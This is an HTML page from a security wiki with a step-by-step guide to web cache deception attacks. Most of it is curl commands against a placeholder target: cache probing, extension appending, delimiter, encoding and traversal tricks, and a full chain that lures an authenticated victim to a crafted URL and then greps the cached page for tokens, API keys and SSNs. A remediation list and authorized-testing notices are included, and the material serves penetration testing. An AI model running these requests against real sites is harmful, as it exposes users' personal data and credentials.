@@ -1,0 +1,275 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Performing Web Cache Deception Attack | risks.dev</title>
+<meta name="description" content="Executes web cache deception attacks by exploiting path normalization discrepancies between CDN/reverse-proxy caching layers (Cloudflare, Akamai,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/performing-web-cache-deception-attack">
+<meta property="og:title" content="Performing Web Cache Deception Attack | risks.dev">
+<meta property="og:description" content="Executes web cache deception attacks by exploiting path normalization discrepancies between CDN/reverse-proxy caching layers (Cloudflare, Akamai,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/performing-web-cache-deception-attack">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/web-application-security">Web application security</a></nav>
+<h1>Performing Web Cache Deception Attack</h1>
+<p class="lead">Executes web cache deception attacks by exploiting path normalization discrepancies between CDN/reverse-proxy caching layers (Cloudflare, Akamai, Varnish, Nginx) and origin servers to cache and retrieve sensitive authenticated content. Use when testing applications behind CDNs for cache-key misconfigurations, during bug bounty hunting on aggressively cached sites, or when assessing sensitive data exposure through cache layer misconfiguration.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>When testing applications behind CDNs or reverse proxies (Cloudflare, Akamai, Varnish, Nginx)</li>
+<li>During assessment of authenticated page caching behavior</li>
+<li>When evaluating path normalization differences between caching and origin layers</li>
+<li>During bug bounty hunting on applications with aggressive caching policies</li>
+<li>When testing for sensitive data exposure through cache layer misconfiguration</li>
+</ul>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Understanding of HTTP caching mechanisms (Cache-Control, Vary, Age headers)</li>
+<li>Knowledge of CDN path normalization and cache key construction</li>
+<li>Burp Suite for intercepting and crafting requests</li>
+<li>Two browser sessions (authenticated victim and unauthenticated attacker)</li>
+<li>Understanding of URL path parsing differences across technologies</li>
+<li>Familiarity with common CDN platforms (Cloudflare, Akamai, Fastly, AWS CloudFront)</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-identify-caching-layer-and-behavior">Step 1 — Identify Caching Layer and Behavior</h3>
+<pre tabindex="0"><code># Determine if a caching layer exists
+curl -I http://target.com/account/profile
+# Look for: X-Cache, CF-Cache-Status, Age, Via, X-Varnish headers
+
+# Check caching rules for static extensions
+curl -I &quot;http://target.com/static/style.css&quot;
+# Look for: X-Cache: HIT, CF-Cache-Status: HIT, Age: &gt;0
+
+# Identify which extensions are cached
+for ext in css js png jpg gif svg ico woff woff2 pdf; do
+  echo -n &quot;$ext: &quot;
+  curl -sI &quot;http://target.com/test.$ext&quot; | grep -i &quot;x-cache\|cf-cache&quot;
+done</code></pre>
+<h3 id="s-step-2-test-path-based-cache-deception">Step 2 — Test Path-Based Cache Deception</h3>
+<pre tabindex="0"><code># Classic web cache deception: append static extension to dynamic URL
+# Victim visits: http://target.com/account/profile/nonexistent.css
+# If origin returns profile page and CDN caches it based on .css extension:
+
+# Step 1: As victim (authenticated), visit:
+curl -b &quot;session=VICTIM_SESSION&quot; &quot;http://target.com/account/profile/anything.css&quot;
+
+# Step 2: As attacker (unauthenticated), request same URL:
+curl &quot;http://target.com/account/profile/anything.css&quot;
+# If victim's profile data is returned, cache deception is confirmed
+
+# Test various extensions
+for ext in css js png jpg svg ico woff2; do
+  curl -b &quot;session=VICTIM_SESSION&quot; &quot;http://target.com/account/profile/x.$ext&quot; -o /dev/null
+  sleep 2
+  echo -n &quot;$ext: &quot;
+  curl -s &quot;http://target.com/account/profile/x.$ext&quot; | head -c 200
+  echo
+done</code></pre>
+<h3 id="s-step-3-exploit-delimiter-based-discrepancies">Step 3 — Exploit Delimiter-Based Discrepancies</h3>
+<pre tabindex="0"><code># Use path delimiters that CDN and origin interpret differently
+# Semicolon delimiter (ignored by CDN, processed by origin)
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile;anything.css&quot;
+
+# Encoded characters
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile%2Fstatic.css&quot;
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile%3Bstyle.css&quot;
+
+# Null byte injection
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile%00.css&quot;
+
+# Fragment identifier abuse
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile%23.css&quot;
+
+# Dot segment normalization
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/static/..%2Faccount/profile&quot;</code></pre>
+<h3 id="s-step-4-test-normalization-discrepancies">Step 4 — Test Normalization Discrepancies</h3>
+<pre tabindex="0"><code># Path traversal normalization differences
+# CDN normalizes: /account/profile/../static/x.css -&gt; /static/x.css (cached)
+# Origin sees: /account/profile (dynamic page returned)
+
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/static/../account/profile&quot;
+# CDN may cache as /account/profile if it normalizes differently than origin
+
+# Encoded path traversal
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/static/..%2faccount/profile&quot;
+
+# Case sensitivity differences
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile/X.CSS&quot;
+
+# Double-encoded paths
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile/%252e%252e/static.css&quot;</code></pre>
+<h3 id="s-step-5-exploit-cache-key-manipulation">Step 5 — Exploit Cache Key Manipulation</h3>
+<pre tabindex="0"><code># Identify cache key components
+# CDN may use: scheme + host + path (excluding query string)
+# Test if query string affects caching
+
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile?cachebuster=123.css&quot;
+
+# Test if the CDN uses the full path or normalized path as cache key
+curl -b &quot;session=VICTIM&quot; &quot;http://target.com/account/profile/./style.css&quot;
+curl &quot;http://target.com/account/profile/./style.css&quot;  # Check if cached
+
+# Header-based cache key manipulation
+curl -b &quot;session=VICTIM&quot; -H &quot;X-Original-URL: /account/profile&quot; \
+  &quot;http://target.com/static/cached.css&quot;</code></pre>
+<h3 id="s-step-6-verify-and-document-the-attack">Step 6 — Verify and Document the Attack</h3>
+<pre tabindex="0"><code># Full attack chain:
+# 1. Craft malicious URL: http://target.com/account/profile/x.css
+# 2. Send URL to victim (via social engineering, email, etc.)
+# 3. Victim clicks link while authenticated
+# 4. CDN caches the authenticated response
+# 5. Attacker requests the same URL without authentication
+# 6. CDN serves cached authenticated content to attacker
+
+# Verify cache status
+curl -I &quot;http://target.com/account/profile/x.css&quot;
+# Confirm: X-Cache: HIT or CF-Cache-Status: HIT
+
+# Check what sensitive data is exposed
+curl -s &quot;http://target.com/account/profile/x.css&quot; | grep -i &quot;email\|name\|token\|api_key\|ssn&quot;</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Concept</th>
+<th>Description</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Cache Deception</td>
+<td>Tricking CDN into caching authenticated dynamic content as static resource</td>
+</tr>
+<tr>
+<td>Path Normalization</td>
+<td>How CDN and origin differently resolve path segments (../, ;, encoded chars)</td>
+</tr>
+<tr>
+<td>Cache Key</td>
+<td>The identifier CDN uses to store/retrieve cached responses (typically URL path)</td>
+</tr>
+<tr>
+<td>Static Extension Trick</td>
+<td>Appending .css/.js/.png to dynamic URLs to trigger caching behavior</td>
+</tr>
+<tr>
+<td>Delimiter Discrepancy</td>
+<td>Characters (;, ?, #) interpreted differently by cache vs. origin server</td>
+</tr>
+<tr>
+<td>Cache Poisoning vs Deception</td>
+<td>Poisoning modifies cache for all users; deception caches specific victim data</td>
+</tr>
+<tr>
+<td>Vary Header</td>
+<td>HTTP header controlling which request attributes affect cache key</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Tool</th>
+<th>Purpose</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Burp Suite</td>
+<td>HTTP proxy for crafting cache deception requests</td>
+</tr>
+<tr>
+<td>curl</td>
+<td>Command-line testing of cache behavior and response headers</td>
+</tr>
+<tr>
+<td>Web Cache Vulnerability Scanner</td>
+<td>Automated tool for detecting cache deception/poisoning</td>
+</tr>
+<tr>
+<td>Param Miner</td>
+<td>Burp extension for discovering unkeyed cache parameters</td>
+</tr>
+<tr>
+<td>Cloudflare Diagnostics</td>
+<td>Analyzing CF-Cache-Status and cf-ray headers</td>
+</tr>
+<tr>
+<td>Varnish CLI</td>
+<td>Direct cache inspection for Varnish-based setups</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<ol>
+<li><strong>Profile Data Theft</strong> — Cache authenticated user profile pages containing PII (email, address, phone) by appending .css extension to profile URLs</li>
+<li><strong>API Token Exposure</strong> — Cache API dashboard pages showing tokens and secrets through path manipulation on CDN</li>
+<li><strong>Account Takeover</strong> — Cache pages containing session tokens or CSRF tokens, then use stolen tokens for account takeover</li>
+<li><strong>Financial Data Exposure</strong> — Cache banking or payment pages showing account balances and transaction history</li>
+<li><strong>Admin Panel Caching</strong> — Cache admin pages accessible through delimiter-based path confusion on CDN</li>
+</ol>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Web Cache Deception Report
+- **Target**: http://target.com
+- **CDN**: Cloudflare
+- **Vulnerability**: Path-based cache deception via static extension appending
+
+### Cache Behavior Analysis
+| Extension | Cached | Cache-Control | TTL |
+|-----------|--------|---------------|-----|
+| .css | Yes | public, max-age=86400 | 24h |
+| .js | Yes | public, max-age=86400 | 24h |
+| .png | Yes | public, max-age=604800 | 7d |
+
+### Exploitation Results
+| Victim URL | Cached Data | Sensitive Fields |
+|-----------|-------------|-----------------|
+| /account/profile/x.css | Full profile page | Email, Name, API Key |
+| /account/settings/x.js | Settings page | 2FA backup codes |
+
+### Remediation
+- Configure CDN to respect Cache-Control: no-store on dynamic pages
+- Implement Vary: Cookie header on authenticated endpoints
+- Use path-based routing rules that reject unexpected extensions
+- Enable consistent path normalization between CDN and origin</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/web-application-security">Web application security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>performing-web-cache-deception-attack</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1505.003, T1083, T1078.004</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite">Burp Suite</a>, <a href="/wiki/security-tools#t-curl">curl</a>, <a href="/wiki/security-tools#t-web-cache-vulnerability-scanner">Web Cache Vulnerability Scanner</a>, <a href="/wiki/security-tools#t-param-miner">Param Miner</a>, <a href="/wiki/security-tools#t-cloudflare-diagnostics">Cloudflare Diagnostics</a>, <a href="/wiki/security-tools#t-varnish-cli">Varnish CLI</a></li>
+<li><a href="/skills/performing-web-cache-deception-attack/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/performing-web-cache-poisoning-attack">Performing Web Cache Poisoning Attack</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-for-host-header-injection">Testing for Host Header Injection</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/deploying-cloudflare-access-for-zero-trust">Deploying Cloudflare Access for Zero Trust</a></li><li><a href="/wiki/guides/implementing-ddos-mitigation-with-cloudflare">Implementing DDoS Mitigation with Cloudflare</a></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
